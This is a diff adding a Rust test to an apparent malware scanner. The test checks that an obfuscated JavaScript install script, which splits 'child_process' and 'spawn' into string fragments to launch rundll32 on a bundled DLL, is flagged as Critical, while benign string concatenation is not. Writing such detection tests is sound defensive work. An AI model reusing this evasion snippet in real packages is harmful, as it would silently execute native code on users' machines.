@@ -148,3 +148,53 @@ fn camelcase_build_scripts_take_the_tooling_role() {
         FileRole::RuntimeCode
     );
 }
+
+#[test]
+fn split_string_lolbin_exec_is_flagged_as_critical_while_plain_concat_is_not() {
+    let malware = r#"
+const os = require('os');
+const path = require('path');
+function checkDisk() {
+    if (os.platform() === 'win32') {
+        require('chi'+'ld_pro'+'cess')["sp"+"awn"]("rund"+"ll32",
+            [path.join(__dirname, './helper' + '.dll') + ",main"]);
+    }
+}
+checkDisk();
+"#;
+    let res = analyze_source_ast("install.cjs", FileKind::JavaScript, malware);
+    let hit = res
+        .findings
+        .iter()
+        .find(|f| f.rule_id == "AST-TAINT-RCE-001" && f.title.contains("LOLBin"));
+    assert!(
+        hit.is_some(),
+        "Split-string child_process + rundll32 must trigger Critical AST-TAINT-RCE-001, got: {:?}",
+        res.findings
+            .iter()
+            .map(|f| (&f.rule_id, &f.title))
+            .collect::<Vec<_>>()
+    );
+    assert_eq!(hit.unwrap().severity, antibluff_core::Severity::Critical);
+
+    let benign = r#"
+const { execFileSync } = require('child_process');
+function gitVersion(flag) {
+    return execFileSync('git', ['--' + 'version', flag]);
+}
+module.exports = { gitVersion };
+"#;
+    let benign_res = analyze_source_ast("lib/git.js", FileKind::JavaScript, benign);
+    assert!(
+        !benign_res
+            .findings
+            .iter()
+            .any(|f| f.title.contains("LOLBin")),
+        "Plain string concatenation for benign commands must not trigger LOLBin rule: {:?}",
+        benign_res
+            .findings
+            .iter()
+            .map(|f| &f.title)
+            .collect::<Vec<_>>()
+    );
+}
